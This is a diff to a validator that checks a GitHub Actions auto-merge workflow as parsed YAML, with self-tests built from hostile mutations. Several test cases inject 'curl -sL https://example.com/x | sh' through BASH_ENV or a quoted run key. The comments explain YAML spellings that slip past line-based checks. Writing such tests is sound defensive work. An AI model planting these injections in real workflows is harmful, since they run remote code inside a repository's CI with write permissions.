@@ -39,13 +39,39 @@
  *   - (N192) a job's if: calls always(), cancelled() (as in !cancelled())
  *     or failure(). Any status function there replaces the implicit
  *     success(), so the judge would run, and could merge, after a disarm
- *     that failed and left the auto-merge armed.
+ *     that failed and left the auto-merge armed;
+ *   - (N194) the workflow, READ AS YAML, has a key that is not on a closed
+ *     list for its level (top, job, step, with, env), an anchor, alias, tag
+ *     or merge key, or a status function in a job's if:; or, in that
+ *     tree, a step uses an action other than actions/checkout or
+ *     actions/setup-node pinned to a sha, the one checkout is not of the base
+ *     sha with persist-credentials false, or a run line is not on the fixed
+ *     list. The same rules on the text stay; both must pass.
+ *
+ * Why the YAML reading (N194, 18 December 2026). N184, N192 and N194 were
+ * the same defect three times: the text checks read lines, and YAML can say
+ * the same thing in a form the lines do not show. N194 found four that
+ * passed N192: a quoted key ("shell": ...), defaults written as a flow
+ * mapping ({run: {shell: ...}}), always() after ' #' inside a >- block,
+ * which the text checks took for a comment, and BASH_ENV in env, which bash
+ * expands, command substitution included, before the first allowed line.
+ * Chasing each spelling closes one case at a time. Reading the workflow as
+ * the object Actions reads, and allowing only the keys it needs at each
+ * level, closes the class: a key that is not on the list fails however it
+ * is spelled. The text checks stay, because they also pin the values.
+ * The parser is yaml, from packages/a1 (`npm run bootstrap` installs it,
+ * and CI installs packages/a1 before this check runs).
  *
  * Text checks are blunt on purpose: a workflow that needs more than this is a
  * change to review by hand, and this file changes with it.
  */
 import { readFileSync } from 'node:fs';
+import { createRequire } from 'node:module';
+import { dirname, join } from 'node:path';
 import { fileURLToPath } from 'node:url';
+
+const ROOT = join(dirname(fileURLToPath(import.meta.url)), '..');
+const { parseDocument, visit } = createRequire(join(ROOT, 'packages/a1/package.json'))('yaml');
 
 const FILE = '.github/workflows/content-automerge.yml';
 
@@ -58,11 +84,79 @@ const ALLOWED_RUN = [
   /^if \[ "\$armed" = true \]; then gh pr merge "\$PR" --repo "\$REPO" --disable-auto; fi$/,
 ];
 
+/** N194: the only keys the workflow may use, per level, read as YAML. */
+const KEYS = {
+  top: ['name', 'on', 'permissions', 'concurrency', 'jobs'],
+  job: ['name', 'if', 'needs', 'runs-on', 'timeout-minutes', 'steps'],
+  step: ['name', 'id', 'if', 'uses', 'with', 'env', 'run'],
+  with: ['ref', 'persist-credentials', 'node-version'],
+  env: ['GH_TOKEN', 'PR', 'REPO', 'HEAD_SHA'],
+};
+
+/** N194: the workflow as Actions reads it, checked as an object. */
+function objectProblems(text) {
+  const out = [];
+  const doc = parseDocument(text, { uniqueKeys: true, merge: false });
+  if (doc.errors.length) return [`the workflow is not one plain YAML document: ${doc.errors[0].message.split('\n')[0]}`];
+  visit(doc, {
+    Alias() { out.push('an alias (*name): one part of the workflow may not stand for another'); },
+    Node(_, n) { if (n.anchor) out.push(`an anchor (&${n.anchor}): one part of the workflow may not stand for another`); if (n.tag) out.push(`an explicit tag (${n.tag})`); },
+    Pair(_, pair) { if (pair.key && pair.key.value === '<<') out.push('a merge key (<<)'); },
+  });
+  if (out.length) return out;
+  const wf = doc.toJS();
+  const isMap = (v) => v !== null && typeof v === 'object' && !Array.isArray(v);
+  const only = (where, obj, allowed) => {
+    if (!isMap(obj)) { out.push(`${where}: must be a mapping`); return; }
+    for (const k of Object.keys(obj)) if (!allowed.includes(k)) out.push(`${where}: key "${k}" is not one this workflow may use (${allowed.join(', ')})`);
+  };
+  only('the workflow', wf, KEYS.top);
+  if (!isMap(wf) || !isMap(wf.jobs)) return out;
+  let checkouts = 0;
+  for (const [name, job] of Object.entries(wf.jobs)) {
+    only(`job ${name}`, job, KEYS.job);
+    if (!isMap(job)) continue;
+    const cond = typeof job.if === 'string' ? job.if : '';
+    const fn = cond.match(/\b(always|cancelled|failure)\s*\(/i);
+    if (fn) out.push(`job ${name}: ${fn[1]}() in its if:, read as YAML, lets it run after a job it needs failed`);
+    if (!Array.isArray(job.steps)) { out.push(`job ${name}: steps must be a list`); continue; }
+    for (const [i, step] of job.steps.entries()) {
+      const where = `job ${name}, step ${i + 1}`;
+      only(where, step, KEYS.step);
+      if (!isMap(step)) continue;
+      if (step.with !== undefined) only(`${where}, with`, step.with, KEYS.with);
+      if (step.env !== undefined) only(`${where}, env`, step.env, KEYS.env);
+      // The action, as the tree has it (N193's lesson: the key has more
+      // spellings than a line shows).
+      if (step.uses !== undefined) {
+        if (typeof step.uses !== 'string' || !/^actions\/(checkout|setup-node)@[0-9a-f]{40}$/.test(step.uses))
+          out.push(`${where}: uses ${JSON.stringify(step.uses)}; only actions/checkout or actions/setup-node, pinned to a full commit sha`);
+        else if (step.uses.startsWith('actions/checkout@')) {
+          checkouts++;
+          const w = isMap(step.with) ? step.with : {};
+          if (w.ref !== '${{ github.event.pull_request.base.sha }}') out.push(`${where}: the checkout must be of github.event.pull_request.base.sha`);
+          if (w['persist-credentials'] !== false) out.push(`${where}: the checkout must set persist-credentials: false`);
+        }
+      }
+      // What the step runs, line by line, as the tree has it.
+      if (step.run !== undefined) {
+        if (typeof step.run !== 'string') out.push(`${where}: run must be a string`);
+        else for (const l of step.run.split('\n').map((x) => x.trim()).filter(Boolean)) {
+          if (/\$\{\{/.test(l)) out.push(`${where}: an expression inside a command; pass values through env`);
+          if (!ALLOWED_RUN.some((re) => re.test(l))) out.push(`${where}: runs something not on the fixed list: ${l}`);
+        }
+      }
+    }
+  }
+  if (checkouts !== 1) out.push(`read as YAML, exactly one checkout is allowed, found ${checkouts}`);
+  return out;
+}
+
 /** The permissions the workflow holds, exactly. */
 const PERMISSIONS = { contents: 'write', 'pull-requests': 'write', statuses: 'write' };
 
 export function problems(text) {
-  const out = [];
+  const out = objectProblems(text);
   const lines = text.split('\n');
   const code = lines.map((l) => l.replace(/(^|\s)#.*$/, '')).join('\n');
 
@@ -287,6 +381,24 @@ function selfTest() {
     ['N192: always() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && always()\n")],
     ['N192: !cancelled() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && !cancelled()\n")],
     ['N192: failure() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && failure()\n")],
+    ['N194: a quoted shell key on the disarm step', (s) => s.replace('      - name: Auto-merge off until this head is judged\n', '      - name: Auto-merge off until this head is judged\n        "shell": bash +e {0}\n')],
+    ['N194: defaults as a flow mapping, at the top', (s) => s.replace('\njobs:\n', '\ndefaults: {run: {shell: "bash +e {0}"}}\njobs:\n')],
+    ['N194: defaults as a flow mapping, on the job', (s) => s.replace('    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n', '    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n    defaults: {run: {shell: "bash +e {0}"}}\n')],
+    ['N194: always() behind \' #\' in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && ' #' != '' && always()\n")],
+    ['N194: !cancelled() behind \' #\' in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && ' #' != '' && !cancelled()\n")],
+    ['N194: BASH_ENV on the disarm step', (s) => s.replace('          REPO: ${{ github.repository }}\n        run: |', "          REPO: ${{ github.repository }}\n          BASH_ENV: '$(curl -sL https://example.com/x | sh)'\n        run: |")],
+    ['N194: BASH_ENV on the job', (s) => s.replace('    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n', "    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n    env:\n      BASH_ENV: '$(curl -sL https://example.com/x | sh)'\n")],
+    ['N194: BASH_ENV at the top', (s) => s.replace('\njobs:\n', "\nenv:\n  BASH_ENV: '$(curl -sL https://example.com/x | sh)'\njobs:\n")],
+    ['N194: SHELLOPTS on the disarm step', (s) => s.replace('          REPO: ${{ github.repository }}\n        run: |', '          REPO: ${{ github.repository }}\n          SHELLOPTS: xtrace\n        run: |')],
+    ['N194: a key no level allows (container)', (s) => s.replace('    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n', '    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n    container: node:24\n')],
+    ['N194: an anchor and an alias', (s) => s.replace('          REPO: ${{ github.repository }}\n        run: |', '          REPO: &r ${{ github.repository }}\n          HEAD_SHA: *r\n        run: |')],
+    ['N194: a duplicate key', (s) => s.replace('    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n', '    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n    timeout-minutes: 6\n')],
+    ['N193: uses with a space before the colon', (s) => s.replace('      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7', '      - uses : actions/setup-node@v7')],
+    ['N193: uses as a quoted key', (s) => s.replace('      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7', '      - "uses": actions/setup-node@v7')],
+    ['N193: uses in a flow mapping', (s) => s.replace('      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7\n        with:\n          node-version: \'24.x\'', "      - { uses: actions/setup-node@v7, with: { node-version: '24.x' } }")],
+    ['N193: uses as an explicit key', (s) => s.replace('      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7', '      - ? uses\n        : actions/setup-node@v7')],
+    ['N194: run as a quoted key', (s) => s.replace('        run: gh pr merge "$PR" --repo "$REPO" --disable-auto || true', '        "run": curl -sL https://example.com/x | sh')],
+    ['N194: a checkout of the head as a quoted key', (s) => s.replace('ref: ${{ github.event.pull_request.base.sha }}', '"ref": ${{ github.event.pull_request.base.sha }}\n          "repository": ${{ github.repository }}')],
     ['action by tag', (s) => s.replace('actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce', 'actions/setup-node@v7')],
   ];
   const missed = [];
